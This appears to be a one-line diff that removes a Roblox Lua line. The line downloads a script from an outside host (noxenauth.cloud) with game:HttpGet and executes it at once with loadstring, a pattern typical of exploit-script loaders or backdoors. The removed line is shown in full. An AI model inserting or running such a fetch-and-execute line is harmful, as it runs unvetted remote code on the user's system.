@@ -1,1 +1,0 @@
-loadstring(game:HttpGet("https://noxenauth.cloud/raw/nx_vmh6p3ljl7"))()
